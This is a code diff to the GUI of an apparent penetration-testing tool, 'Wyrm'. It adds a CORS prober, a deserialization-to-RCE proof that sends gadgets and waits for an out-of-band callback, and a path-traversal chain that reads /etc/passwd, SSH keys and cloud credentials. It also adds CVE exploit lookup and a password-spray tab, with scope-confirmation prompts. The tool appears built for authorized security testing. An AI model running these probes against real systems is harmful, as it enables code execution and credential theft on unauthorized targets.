@@ -19,7 +19,8 @@ from PySide6.QtWidgets import QButtonGroup, QCheckBox, QComboBox, QFileDialog, Q
 # split_request / compose_request are shared (also used by Intruder and the Proxy intercept editor).
 from .common import BodyHighlighter, RawRequestHighlighter, _format_response, _pane, compose_request, mono, split_request
 from ..security import apiauthz, graphql as gql, reqexport, tools
-from ..security import apispec, bola, cachedeception, cachepoison, desync, hostheader, smuggle
+from ..security import apispec, bola, cachedeception, cachepoison, cors, deser, desync, exploit, exploitmatch
+from ..security import filechain, hostheader, secsearch, smuggle, spray
 from ..widgets import SkeletonOverlay, WrapRow
 
 
@@ -60,6 +61,9 @@ class ToolsTab(QWidget):
                               ("GraphQL", self._graphql), ("API Authz", self._apiauthz),
                               ("Smuggle", self._smuggle), ("Cache Poison", self._cachepoison),
                               ("Cache Deception", self._cachedeception), ("Host Header", self._hostheader),
+                              ("CORS", self._cors),
+                              ("Deserialize", self._deser), ("File → RCE", self._filechain),
+                              ("CVE Exploits", self._cveexp), ("Password Spray", self._spray),
                               ("Match & Replace", self._rewrite),
                               ("Exploit", self._exploit), ("AI Triage", self._triage)):
             self._builders[name] = builder
@@ -1632,12 +1636,18 @@ class ToolsTab(QWidget):
         b.setToolTip("Send the request once per host header with a canary domain and classify each reflection")
         b.clicked.connect(self._hostheader_run)
         brow.addWidget(b)
+        self.hh_add = QPushButton("Add to findings")
+        self.hh_add.setToolTip("Save the worst host-header reflection as a report finding")
+        self.hh_add.clicked.connect(self._hostheader_add_finding)
+        self.hh_add.setEnabled(False)
+        brow.addWidget(self.hh_add)
         brow.addStretch(1)
         v.addLayout(brow)
 
         self.hh_out = QTextBrowser()
         self.hh_out.setOpenLinks(False)
         v.addWidget(self.hh_out, 1)
+        self._hh_finding = None
         return w
 
     def _hostheader_guard(self, host: str) -> bool:
@@ -1667,6 +1677,9 @@ class ToolsTab(QWidget):
         if not self._hostheader_guard(host):
             return
         base = raw if "://" in raw else "https://" + raw
+        self._hh_url = base
+        self._hh_finding = None
+        self.hh_add.setEnabled(False)
         extra = tools.parse_headers(self.hh_headers.toPlainText())
         timeout = float(self.hh_timeout.value())
         token = secrets.token_hex(4)
@@ -1714,6 +1727,1000 @@ class ToolsTab(QWidget):
                      "open-redirect poisoning — confirm the sink is reachable by a victim before reporting. This "
                      "probe never fires a real reset email or poisons a shared cache.</p>")
         self.hh_out.setHtml("".join(parts))
+        # Offer to save the worst reflection as a finding.
+        hits = [v for v in verdicts if v["vulnerable"]]
+        if hits:
+            top = max(hits, key=lambda v: v["severity"])
+            sev = {3: "high", 2: "medium", 1: "low"}.get(top["severity"], "low")
+            ev = []
+            for v in hits:
+                ev.append(f"[{v['header']}] {v['detail']}")
+                ev += [f"    {s['where']}: {s['detail'][:300]}" for s in v["sinks"]]
+            self._hh_finding = {
+                "title": f"Host-header injection via {top['header']}",
+                "severity": sev,
+                "url": getattr(self, "_hh_url", ""),
+                "description": "A spoofed host header is reflected into a security-sensitive sink. " + top["detail"],
+                "evidence": "Host-header reflection probe (canary host):\n" + "\n".join(ev),
+            }
+            self.hh_add.setEnabled(True)
+        else:
+            self._hh_finding = None
+            self.hh_add.setEnabled(False)
+
+    def _hostheader_add_finding(self):
+        f = getattr(self, "_hh_finding", None)
+        if not f:
+            return
+        self.win.add_finding_dialog(title=f["title"], severity=f["severity"], url=f["url"],
+                                    description=f["description"], evidence=f["evidence"])
+
+    # ----------------------------------------------------------------- CORS misconfiguration prober
+    _CORS_COLOURS = {"critical": "#da1e28", "high": "#da1e28", "medium": "#ff832b", "low": "#f1c21b",
+                     "info": "#8d8d8d", "safe": "#24a148"}
+
+    def _cors(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>Probe CORS trust.</b> Wyrm requests the endpoint once per forged <code>Origin</code> (an arbitrary "
+            "site, <code>null</code>, your-domain-as-a-prefix, an arbitrary subdomain, an http downgrade) and "
+            "classifies the <code>Access-Control-Allow-Origin</code> / <code>Allow-Credentials</code> it gets back. "
+            "A reflected origin <b>with credentials</b> lets any site read this user's authenticated responses. "
+            "<b>Non-destructive</b> — it only sets an Origin header and reads CORS headers. In-scope targets only.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        urow = QHBoxLayout()
+        urow.addWidget(QLabel("Target"))
+        self.cr_url = mono(QLineEdit())
+        self.cr_url.setPlaceholderText("https://api.target/account")
+        urow.addWidget(self.cr_url, 1)
+        urow.addWidget(QLabel("Timeout"))
+        self.cr_timeout = QSpinBox()
+        self.cr_timeout.setRange(5, 30)
+        self.cr_timeout.setValue(15)
+        self.cr_timeout.setSuffix(" s")
+        urow.addWidget(self.cr_timeout)
+        v.addLayout(urow)
+
+        v.addWidget(QLabel("Extra headers (optional — e.g. a session Cookie to reach an authenticated endpoint)"))
+        self.cr_headers = mono(QPlainTextEdit())
+        self.cr_headers.setPlaceholderText("Cookie: session=…")
+        self.cr_headers.setFixedHeight(56)
+        v.addWidget(self.cr_headers)
+
+        brow = QHBoxLayout()
+        b = QPushButton("Probe CORS")
+        b.setToolTip("Send the request once per forged Origin and classify the CORS response")
+        b.clicked.connect(self._cors_run)
+        brow.addWidget(b)
+        self.cr_add = QPushButton("Add to findings")
+        self.cr_add.setToolTip("Save the worst CORS result as a report finding")
+        self.cr_add.clicked.connect(self._cors_add_finding)
+        self.cr_add.setEnabled(False)
+        brow.addWidget(self.cr_add)
+        brow.addStretch(1)
+        v.addLayout(brow)
+
+        self.cr_out = QTextBrowser()
+        self.cr_out.setOpenLinks(False)
+        v.addWidget(self.cr_out, 1)
+        self._cors_finding = None
+        return w
+
+    def _cors_guard(self, host: str) -> bool:
+        eng = self.win.engagement
+        if eng and eng.scope and not eng.in_scope(host) and host not in self._confirmed_hosts:
+            ok = QMessageBox.question(
+                self, "Run a CORS probe on an out-of-scope host?",
+                f"<b>{host}</b> is not in the scope of engagement '{eng.name}'.\n\n"
+                "The CORS probe sends requests with forged Origin headers. Only test systems you are authorized "
+                "to test. Proceed?",
+                QMessageBox.StandardButton.Yes | QMessageBox.StandardButton.No, QMessageBox.StandardButton.No)
+            if ok != QMessageBox.StandardButton.Yes:
+                return False
+            self._confirmed_hosts.add(host)
+        return True
+
+    def _cors_run(self):
+        raw = self.cr_url.text().strip()
+        if not raw:
+            self.win.toast("Enter the target URL first.", 3000)
+            return
+        base = raw if "://" in raw else "https://" + raw
+        host = urlparse(base).hostname
+        if not host:
+            self.win.toast("Enter a valid URL.", 3000)
+            return
+        if not self._cors_guard(host):
+            return
+        self._cors_url = base
+        self._cors_finding = None
+        self.cr_add.setEnabled(False)
+        origins = cors.probe_origins(base)
+        extra = tools.parse_headers(self.cr_headers.toPlainText())
+        timeout = float(self.cr_timeout.value())
+        px = self.win.proxies() if hasattr(self.win, "proxies") else None
+        vf = self.win.verify_tls() if hasattr(self.win, "verify_tls") else True
+        self.cr_out.setHtml("<p style='color:#8d8d8d'>Requesting the endpoint once per forged Origin…</p>")
+
+        def work():
+            import requests
+            rows = []
+            for o in origins:
+                headers = dict(extra)
+                headers["Origin"] = o["origin"]
+                r = requests.get(base, headers=headers, timeout=timeout, proxies=px, verify=vf,
+                                 allow_redirects=False)
+                rows.append({"origin": o["origin"], "label": o["label"], "note": o["note"],
+                             "result": cors.classify(o["origin"], dict(r.headers))})
+            # A preflight (OPTIONS) probe with the arbitrary origin — catches a permissive credentialed write
+            # that the simple GET check misses.
+            atk = "https://" + cors.ATTACKER
+            try:
+                hdrs = dict(extra)
+                hdrs.update({"Origin": atk, "Access-Control-Request-Method": "PUT",
+                             "Access-Control-Request-Headers": "x-wyrm-probe"})
+                pr = requests.options(base, headers=hdrs, timeout=timeout, proxies=px, verify=vf,
+                                      allow_redirects=False)
+                rows.append({"origin": atk, "label": "Preflight (OPTIONS, PUT)",
+                             "note": "Whether a credentialed cross-origin write is approved.",
+                             "result": cors.classify_preflight(atk, dict(pr.headers))})
+            except requests.RequestException:
+                pass   # a server that rejects OPTIONS outright is fine — just skip the preflight row
+            return rows
+
+        self.win.runner.run(work, self._cors_show)
+
+    def _cors_show(self, ok, result):
+        if not ok:
+            self.cr_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Probe failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = cors.verdict(result)
+        sev = v["severity"]
+        if v["vulnerable"]:
+            head = f"⚠ CORS misconfiguration — worst case: {sev.upper()}"
+        elif sev in ("low",):
+            head = "Minor CORS exposure — review"
+        else:
+            head = "No exploitable CORS misconfiguration across the origins tried"
+        parts = [f"<p style='color:{self._CORS_COLOURS.get(sev, '#8d8d8d')}'><b>{escape(head)}</b></p>"]
+        for row in result:
+            r = row["result"]
+            c = self._CORS_COLOURS.get(r["severity"], "#8d8d8d")
+            acao = r["acao"] or "—"
+            creds = " · <code>Allow-Credentials: true</code>" if r["acac"] else ""
+            parts.append(
+                f"<p style='margin-bottom:2px'><b>{escape(row['label'])}</b> "
+                f"<code>{escape(row['origin'])}</code> → <span style='color:{c}'><b>{escape(r['severity'].upper())}"
+                f"</b></span></p>"
+                f"<p style='margin-top:0;color:#8d8d8d'>ACAO: <code>{escape(acao)}</code>{creds}<br>"
+                f"{escape(r['title'])} — {escape(r['detail'])}</p>")
+        parts.append("<p style='color:#8d8d8d'>Confirm a reflected-with-credentials result by reading an "
+                     "authenticated response from an attacker origin before reporting. The last row is a preflight "
+                     "(OPTIONS) check — a credentialed cross-origin write approved there is worse than a simple "
+                     "read.</p>")
+        self.cr_out.setHtml("".join(parts))
+        # Offer to save a reportable result (anything above safe) as a finding.
+        if sev in ("critical", "high", "medium", "low"):
+            lines = [f"{row['label']} ({row['origin']}): ACAO={row['result']['acao'] or '—'}"
+                     f"{' +credentials' if row['result']['acac'] else ''} [{row['result']['severity']}] "
+                     f"{row['result']['title']}" for row in result]
+            worst = v.get("worst") or {}
+            wr = worst.get("result", {})
+            self._cors_finding = {
+                "title": f"CORS misconfiguration: {wr.get('title', 'permissive cross-origin policy')}",
+                "severity": sev,
+                "url": getattr(self, "_cors_url", ""),
+                "description": "Probed the endpoint with forged Origin headers; "
+                               + (wr.get("detail", "") or "the server returned a permissive CORS policy."),
+                "evidence": "Forged-Origin CORS probe results:\n" + "\n".join(lines),
+            }
+            self.cr_add.setEnabled(True)
+        else:
+            self._cors_finding = None
+            self.cr_add.setEnabled(False)
+
+    def _cors_add_finding(self):
+        f = getattr(self, "_cors_finding", None)
+        if not f:
+            return
+        self.win.add_finding_dialog(title=f["title"], severity=f["severity"], url=f["url"],
+                                    description=f["description"], evidence=f["evidence"])
+
+    # ---------------------------------------------------------------- Deserialize → RCE (OOB-confirmed)
+    def _deser(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>Deserialization → RCE proof.</b> Prove an insecure-deserialization sink runs code — "
+            "<b>non-destructively</b>. Wyrm builds a gadget whose only action is a single callback to your "
+            "<b>OOB listener</b>; a hit there confirms remote code execution without reading, writing or harming "
+            "anything on the target. Paste a captured serialized value to identify the format, or pick one. "
+            "In-scope targets only.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        v.addWidget(QLabel("Captured serialized value (optional — to auto-detect the format)"))
+        self.ds_sample = mono(QPlainTextEdit())
+        self.ds_sample.setPlaceholderText('rO0AB… (Java) · O:4:"User"… (PHP) · a base64 cookie …')
+        self.ds_sample.setFixedHeight(52)
+        v.addWidget(self.ds_sample)
+
+        frow = QHBoxLayout()
+        db = QPushButton("Detect format")
+        db.setToolTip("Identify the serialization format of the pasted blob")
+        db.clicked.connect(self._deser_detect)
+        frow.addWidget(db)
+        frow.addWidget(QLabel("Format"))
+        self.ds_fmt = QComboBox()
+        self.ds_fmt.addItems(["python_pickle", "nodejs", "java", "php", "dotnet", "ruby_marshal"])
+        frow.addWidget(self.ds_fmt)
+        frow.addStretch(1)
+        v.addLayout(frow)
+
+        trow = QHBoxLayout()
+        trow.addWidget(QLabel("Target"))
+        self.ds_url = mono(QLineEdit())
+        self.ds_url.setPlaceholderText("https://app.target/api/profile")
+        trow.addWidget(self.ds_url, 1)
+        v.addLayout(trow)
+
+        irow = QHBoxLayout()
+        irow.addWidget(QLabel("Inject via"))
+        self.ds_where = QComboBox()
+        self.ds_where.addItems(["Cookie", "Query param", "Body form field", "Body (raw)"])
+        irow.addWidget(self.ds_where)
+        irow.addWidget(QLabel("Name"))
+        self.ds_name = mono(QLineEdit())
+        self.ds_name.setPlaceholderText("session / data")
+        self.ds_name.setFixedWidth(150)
+        irow.addWidget(self.ds_name)
+        irow.addWidget(QLabel("Watch"))
+        self.ds_timeout = QSpinBox()
+        self.ds_timeout.setRange(5, 60)
+        self.ds_timeout.setValue(20)
+        self.ds_timeout.setSuffix(" s")
+        irow.addWidget(self.ds_timeout)
+        irow.addStretch(1)
+        v.addLayout(irow)
+
+        v.addWidget(QLabel("Payload to send (Wyrm fills this for pickle / node; for java / php / .NET run the "
+                           "generator it shows, then paste the blob here)"))
+        self.ds_blob = mono(QPlainTextEdit())
+        self.ds_blob.setFixedHeight(52)
+        v.addWidget(self.ds_blob)
+
+        brow = QHBoxLayout()
+        bb = QPushButton("Build proof payload")
+        bb.setToolTip("Arm an OOB callback token and build the benign gadget for the chosen format")
+        bb.clicked.connect(self._deser_build)
+        brow.addWidget(bb)
+        sb = QPushButton("Send && watch OOB")
+        sb.setObjectName("Primary")
+        sb.setToolTip("Inject the payload at the target and watch the OOB listener for the callback")
+        sb.clicked.connect(self._deser_send)
+        brow.addWidget(sb)
+        brow.addStretch(1)
+        v.addLayout(brow)
+
+        self.ds_out = QTextBrowser()
+        self.ds_out.setOpenLinks(False)
+        v.addWidget(self.ds_out, 1)
+        return w
+
+    def _deser_guard(self, host: str) -> bool:
+        eng = self.win.engagement
+        if eng and eng.scope and not eng.in_scope(host) and host not in self._confirmed_hosts:
+            ok = QMessageBox.question(
+                self, "Send a deserialization gadget to an out-of-scope host?",
+                f"<b>{host}</b> is not in the scope of engagement '{eng.name}'.\n\n"
+                "This sends a code-execution gadget (its only action is a benign OOB callback). Only test "
+                "systems you are authorized to test. Proceed?",
+                QMessageBox.StandardButton.Yes | QMessageBox.StandardButton.No, QMessageBox.StandardButton.No)
+            if ok != QMessageBox.StandardButton.Yes:
+                return False
+            self._confirmed_hosts.add(host)
+        return True
+
+    def _deser_detect(self):
+        val = self.ds_sample.toPlainText().strip()
+        if not val:
+            self.win.toast("Paste a captured serialized value first.", 3000)
+            return
+        hit = deser.detect_serialized(val)
+        if not hit:
+            self.ds_out.setHtml("<p style='color:#ff832b'>Not a recognised serialized blob. If you know the "
+                                "platform, pick the format manually.</p>")
+            return
+        self.ds_fmt.setCurrentText(hit["format"])
+        self.ds_out.setHtml(f"<p style='color:#24a148'>Detected <b>{escape(hit['format'])}</b> — "
+                            f"{escape(hit['desc'])} ({escape(hit['encoded'])}).</p>")
+
+    def _deser_oob(self):
+        """The OOB Interactions panel, if the listener is running; else None (with a toast telling the user)."""
+        oobp = getattr(getattr(self.win, "security", None), "oob", None)
+        if oobp is None or not oobp.oob_active():
+            self.ds_out.setHtml("<p style='color:#ff832b'>Start the <b>OOB Interactions</b> listener first "
+                                "(OOB Interactions tab → Start) — the proof needs a callback URL.</p>")
+            return None
+        return oobp
+
+    def _deser_build(self):
+        oobp = self._deser_oob()
+        if oobp is None:
+            return
+        token = secrets.token_hex(5)
+        url = oobp.oob_payload(token)
+        if not url:
+            self.ds_out.setHtml("<p style='color:#ff832b'>OOB listener isn't ready — open OOB Interactions and "
+                                "Start it.</p>")
+            return
+        self._ds_token = token
+        fmt = self.ds_fmt.currentText()
+        p = deser.proof_payload(fmt, url)
+        parts = [f"<p><b>Format:</b> {escape(fmt)}</p>",
+                 f"<p><b>Benign command:</b> <code>{escape(p['cmd'])}</code></p>"]
+        if p.get("ready"):
+            self.ds_blob.setPlainText(p["blob"])
+            parts.append(f"<p style='color:#24a148'>Payload ready in the box below ({escape(p['encoded'])}). "
+                         "Press <b>Send &amp; watch OOB</b>.</p>")
+        else:
+            parts.append(f"<p style='color:#ff832b'>Wyrm can't craft a {escape(fmt)} gadget chain itself — run "
+                         f"<b>{escape(p['tool'])}</b>:</p>"
+                         f"<pre style='white-space:pre-wrap'>{escape(p['generator'])}</pre>"
+                         "<p>then paste the resulting blob into the Payload box and Send.</p>")
+        parts.append(f"<p style='color:#8d8d8d'>{escape(p['note'])}<br>Callback token: "
+                     f"<code>{escape(token)}</code></p>")
+        self.ds_out.setHtml("".join(parts))
+
+    def _deser_send(self):
+        raw = self.ds_url.text().strip()
+        blob = self.ds_blob.toPlainText().strip()
+        if not raw or not blob:
+            self.win.toast("Need a target URL and a payload — press ‘Build proof payload’ first.", 3500)
+            return
+        u = urlparse(raw if "://" in raw else "https://" + raw)
+        host = u.hostname
+        if not host:
+            self.win.toast("Enter a valid URL.", 3000)
+            return
+        token = getattr(self, "_ds_token", None)
+        oobp = self._deser_oob()
+        if not token or oobp is None:
+            if oobp is not None:
+                self.ds_out.setHtml("<p style='color:#ff832b'>Press <b>Build proof payload</b> first — it arms the "
+                                    "OOB callback token.</p>")
+            return
+        if not self._deser_guard(host):
+            return
+        base = raw if "://" in raw else "https://" + raw
+        where = self.ds_where.currentText()
+        name = self.ds_name.text().strip() or "data"
+        timeout = float(self.ds_timeout.value())
+        px = self.win.proxies() if hasattr(self.win, "proxies") else None
+        vf = self.win.verify_tls() if hasattr(self.win, "verify_tls") else True
+        self.ds_out.setHtml("<p style='color:#8d8d8d'>Sending the gadget and watching the OOB listener for a "
+                            "callback…</p>")
+
+        def work():
+            import time as _t
+            from urllib.parse import parse_qsl, urlencode, urlsplit, urlunsplit
+
+            import requests
+            headers, data, target, method = {}, None, base, "GET"
+            if where == "Cookie":
+                headers["Cookie"] = f"{name}={blob}"
+            elif where == "Query param":
+                sp = urlsplit(base)
+                q = dict(parse_qsl(sp.query))
+                q[name] = blob
+                target = urlunsplit((sp.scheme, sp.netloc, sp.path, urlencode(q), sp.fragment))
+            elif where == "Body form field":
+                data, method = {name: blob}, "POST"
+            else:  # Body (raw)
+                data, method = blob.encode("utf-8", "ignore"), "POST"
+            sent, err = True, ""
+            try:
+                requests.request(method, target, headers=headers, data=data, timeout=min(timeout, 20.0),
+                                 proxies=px, verify=vf, allow_redirects=False)
+            except Exception as e:  # noqa: BLE001 - network/TLS errors are reported, not raised
+                sent, err = False, str(e)
+            hit, waited = False, 0.0
+            while waited < timeout:            # poll the OOB listener for our callback token
+                if oobp.oob_hit(token):
+                    hit = True
+                    break
+                _t.sleep(0.5)
+                waited += 0.5
+            return {"sent": sent, "err": err, "hit": hit}
+
+        self.win.runner.run(work, self._deser_show)
+
+    def _deser_show(self, ok, result):
+        if not ok:
+            self.ds_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Send failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = deser.verdict(result["hit"])
+        if v["confirmed"]:
+            colour, head = "#da1e28", "⚠ RCE confirmed — the sink deserialized our gadget and ran the callback"
+        elif result["sent"]:
+            colour, head = "#8d8d8d", "Payload sent — no callback within the watch window"
+        else:
+            colour, head = "#ff832b", "Could not send the payload"
+        parts = [f"<p style='color:{colour}'><b>{escape(head)}</b></p>",
+                 f"<p style='color:#8d8d8d'>{escape(v['detail'])}</p>"]
+        if not result["sent"] and result.get("err"):
+            parts.append(f"<pre style='color:#da1e28;white-space:pre-wrap'>{escape(result['err'])}</pre>")
+        parts.append("<p style='color:#8d8d8d'>No callback doesn't clear the target — try another injection point "
+                     "or gadget family (the chain must match a library the target loads). The payload only fetches "
+                     "your OOB URL; it changes nothing on the target.</p>")
+        self.ds_out.setHtml("".join(parts))
+
+    # ---------------------------------------------------------------- File read/write → RCE chaining
+    def _filechain(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>File → RCE chaining.</b> Turn a file-read or file-write primitive into a concrete RCE path. "
+            "<b>Read chain:</b> Wyrm finds a working path-traversal (reading <code>/etc/passwd</code>), then reads a "
+            "curated set of <b>RCE-enabling files</b> through it (SSH keys, framework secrets, cloud creds) and lists "
+            "the escalation each leak unlocks — confirmed by content, never a guess. <b>Write proof:</b> build a "
+            "<b>benign</b> file whose only action is an OOB callback, to prove an upload directory executes code. "
+            "In-scope targets only.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        # --- Read chain ---
+        v.addWidget(QLabel("<b>Read chain</b> — a file-read sink (a parameter whose value is a file path)"))
+        rrow = QHBoxLayout()
+        rrow.addWidget(QLabel("Target"))
+        self.fc_url = mono(QLineEdit())
+        self.fc_url.setPlaceholderText("https://app.target/download?file=report.pdf")
+        rrow.addWidget(self.fc_url, 1)
+        rrow.addWidget(QLabel("Param"))
+        self.fc_param = mono(QLineEdit())
+        self.fc_param.setPlaceholderText("file")
+        self.fc_param.setFixedWidth(110)
+        rrow.addWidget(self.fc_param)
+        rrow.addWidget(QLabel("Depth"))
+        self.fc_depth = QSpinBox()
+        self.fc_depth.setRange(1, 12)
+        self.fc_depth.setValue(8)
+        rrow.addWidget(self.fc_depth)
+        v.addLayout(rrow)
+        brow = QHBoxLayout()
+        sb = QPushButton("Scan RCE-enabling files")
+        sb.setToolTip("Find a working traversal, then read the curated RCE-enabling files through it")
+        sb.clicked.connect(self._filechain_scan)
+        brow.addWidget(sb)
+        brow.addStretch(1)
+        v.addLayout(brow)
+
+        # --- Write proof ---
+        v.addWidget(QLabel("<b>Write proof</b> — a benign OOB-callback file for an arbitrary-write / upload sink"))
+        wrow = QHBoxLayout()
+        wrow.addWidget(QLabel("Language"))
+        self.fc_lang = QComboBox()
+        self.fc_lang.addItems(list(filechain.WRITE_PROOFS.keys()))
+        wrow.addWidget(self.fc_lang)
+        wb = QPushButton("Build proof file")
+        wb.setToolTip("Arm an OOB token and build a benign callback file to upload")
+        wb.clicked.connect(self._filechain_build_write)
+        wrow.addWidget(wb)
+        ww = QPushButton("Watch OOB")
+        ww.setToolTip("After you upload and trigger the file, watch the OOB listener for the callback")
+        ww.clicked.connect(self._filechain_watch_write)
+        wrow.addWidget(ww)
+        wrow.addStretch(1)
+        v.addLayout(wrow)
+
+        self.fc_out = QTextBrowser()
+        self.fc_out.setOpenLinks(False)
+        v.addWidget(self.fc_out, 1)
+        return w
+
+    def _filechain_guard(self, host: str) -> bool:
+        eng = self.win.engagement
+        if eng and eng.scope and not eng.in_scope(host) and host not in self._confirmed_hosts:
+            ok = QMessageBox.question(
+                self, "Run a file-read RCE chain on an out-of-scope host?",
+                f"<b>{host}</b> is not in the scope of engagement '{eng.name}'.\n\n"
+                "This reads server files through a traversal primitive. Only test systems you are authorized to "
+                "test. Proceed?",
+                QMessageBox.StandardButton.Yes | QMessageBox.StandardButton.No, QMessageBox.StandardButton.No)
+            if ok != QMessageBox.StandardButton.Yes:
+                return False
+            self._confirmed_hosts.add(host)
+        return True
+
+    def _filechain_scan(self):
+        raw = self.fc_url.text().strip()
+        param = self.fc_param.text().strip()
+        if not raw or not param:
+            self.win.toast("Enter the target URL and the file parameter name.", 3500)
+            return
+        u = urlparse(raw if "://" in raw else "https://" + raw)
+        host = u.hostname
+        if not host:
+            self.win.toast("Enter a valid URL.", 3000)
+            return
+        if not self._filechain_guard(host):
+            return
+        base = raw if "://" in raw else "https://" + raw
+        depth = int(self.fc_depth.value())
+        px = self.win.proxies() if hasattr(self.win, "proxies") else None
+        vf = self.win.verify_tls() if hasattr(self.win, "verify_tls") else True
+        self.fc_out.setHtml("<p style='color:#8d8d8d'>Looking for a working traversal, then reading the "
+                            "RCE-enabling files…</p>")
+
+        def send(cand):
+            from urllib.parse import parse_qsl, urlencode, urlsplit, urlunsplit
+
+            import requests
+            sp = urlsplit(base)
+            q = dict(parse_qsl(sp.query))
+            q[param] = cand
+            url = urlunsplit((sp.scheme, sp.netloc, sp.path, urlencode(q), sp.fragment))
+            try:
+                r = requests.get(url, timeout=12.0, proxies=px, verify=vf, allow_redirects=False)
+                return r.text or ""
+            except Exception:  # noqa: BLE001 - unreachable candidate: treat as empty
+                return ""
+
+        def work():
+            # phase 1 — find the traversal style+depth that reads /etc/passwd
+            style_hit, depth_hit = None, None
+            for st in filechain.TRAVERSAL_STYLES:
+                for d in range(1, depth + 1):
+                    if filechain.reads_passwd(send(filechain.build_candidate(st, d, "etc/passwd"))):
+                        style_hit, depth_hit = st, d
+                        break
+                if style_hit:
+                    break
+            if not style_hit:
+                return {"primitive": False, "leaked": []}
+            # phase 2 — read each RCE-enabling file via the working traversal
+            leaked = []
+            for t in filechain.RCE_READ_TARGETS:
+                text = send(filechain.build_candidate(style_hit, depth_hit, t["path"]))
+                if filechain.read_confirmed(text, t):
+                    leaked.append(t["key"])
+            return {"primitive": True, "style": style_hit, "depth": depth_hit, "leaked": leaked}
+
+        self.win.runner.run(work, self._filechain_scan_show)
+
+    def _filechain_scan_show(self, ok, result):
+        if not ok:
+            self.fc_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Scan failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        if not result.get("primitive"):
+            self.fc_out.setHtml("<p style='color:#24a148'>No working path-traversal found on that parameter "
+                                "(couldn't read <code>/etc/passwd</code>). The sink may be safe, or need a "
+                                "different parameter / deeper traversal.</p>")
+            return
+        leaked = result["leaked"]
+        leads = filechain.rce_leads(leaked)
+        prim = f"<code>{escape(filechain.build_candidate(result['style'], result['depth'], 'etc/passwd'))}</code>"
+        if leads:
+            parts = [f"<p style='color:#da1e28'><b>⚠ Arbitrary read confirmed → {len(leads)} RCE lead(s)</b></p>",
+                     f"<p style='color:#8d8d8d'>Working traversal: {prim}</p><ul>"]
+            for lead in leads:
+                parts.append(f"<li style='color:#da1e28'>{escape(lead)}</li>")
+            parts.append("</ul>")
+        else:
+            parts = [f"<p style='color:#ff832b'><b>Arbitrary read confirmed</b> (traversal: {prim})</p>",
+                     "<p style='color:#8d8d8d'>None of the curated RCE-enabling files were readable — the read "
+                     "primitive is real but didn't reach a secret that chains to RCE. Try a deeper traversal or "
+                     "app-specific config paths.</p>"]
+        parts.append("<p style='color:#8d8d8d'>Read-only: Wyrm fetched these files, it changed nothing. Confirm a "
+                     "leaked secret before reporting the chain.</p>")
+        self.fc_out.setHtml("".join(parts))
+
+    def _filechain_build_write(self):
+        oobp = getattr(getattr(self.win, "security", None), "oob", None)
+        if oobp is None or not oobp.oob_active():
+            self.fc_out.setHtml("<p style='color:#ff832b'>Start the <b>OOB Interactions</b> listener first "
+                                "(OOB Interactions tab → Start) — the write proof needs a callback URL.</p>")
+            return
+        token = secrets.token_hex(5)
+        url = oobp.oob_payload(token)
+        if not url:
+            self.fc_out.setHtml("<p style='color:#ff832b'>OOB listener isn't ready — open OOB Interactions and "
+                                "Start it.</p>")
+            return
+        self._fc_token = token
+        p = filechain.write_proof(self.fc_lang.currentText(), url)
+        self.fc_out.setHtml(
+            f"<p><b>Upload this file:</b> <code>{escape(p['filename'])}</code></p>"
+            f"<pre style='white-space:pre-wrap'>{escape(p['content'])}</pre>"
+            f"<p style='color:#8d8d8d'>{escape(p['note'])}<br>Callback token: <code>{escape(token)}</code></p>"
+            "<p style='color:#8d8d8d'>Upload it via the write/upload primitive, request it in the browser, then "
+            "click <b>Watch OOB</b>.</p>")
+
+    def _filechain_watch_write(self):
+        token = getattr(self, "_fc_token", None)
+        oobp = getattr(getattr(self.win, "security", None), "oob", None)
+        if not token or oobp is None or not oobp.oob_active():
+            self.fc_out.setHtml("<p style='color:#ff832b'>Build the proof file first (it arms the OOB token), and "
+                                "keep the OOB listener running.</p>")
+            return
+        timeout = 25.0
+        self.fc_out.append("<p style='color:#8d8d8d'>Watching the OOB listener for the callback…</p>")
+
+        def work():
+            import time as _t
+            waited = 0.0
+            while waited < timeout:
+                if oobp.oob_hit(token):
+                    return True
+                _t.sleep(0.5)
+                waited += 0.5
+            return False
+
+        def done(ok, hit):
+            if not ok:
+                self.fc_out.append(f"<pre style='color:#da1e28'>Watch failed: {escape(str(hit))}</pre>")
+                return
+            vd = filechain.verdict(bool(hit))
+            colour = "#da1e28" if vd["confirmed"] else "#8d8d8d"
+            head = "⚠ RCE confirmed — the uploaded file executed" if vd["confirmed"] else "No callback yet"
+            self.fc_out.append(f"<p style='color:{colour}'><b>{escape(head)}</b><br>{escape(vd['detail'])}</p>")
+
+        self.win.runner.run(work, done)
+
+    # ---------------------------------------------------------------- Known-CVE → pinned public exploit
+    def _cveexp(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>CVE → pinned public exploit.</b> Enter a CVE and Wyrm ranks it by real-world risk (CISA KEV → EPSS "
+            "→ CVSS) and pins the <b>concrete</b> public exploits — vetted Exploit-DB references first, then the "
+            "most-starred GitHub PoC repos — with an exploit-<b>maturity</b> label. This looks up public catalogues "
+            "only; it sends nothing to any target and never runs the exploit. <b>Review external exploit code before "
+            "you run it, and only against authorized targets.</b>")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        row = QHBoxLayout()
+        row.addWidget(QLabel("CVE"))
+        self.cx_id = mono(QLineEdit())
+        self.cx_id.setPlaceholderText("CVE-2021-44228")
+        self.cx_id.returnPressed.connect(self._cveexp_run)
+        row.addWidget(self.cx_id, 1)
+        b = QPushButton("Find exploits")
+        b.clicked.connect(self._cveexp_run)
+        row.addWidget(b)
+        v.addLayout(row)
+
+        self.cx_out = QTextBrowser()
+        self.cx_out.setOpenExternalLinks(True)
+        v.addWidget(self.cx_out, 1)
+        return w
+
+    def _cveexp_run(self):
+        cve = self.cx_id.text().strip().upper()
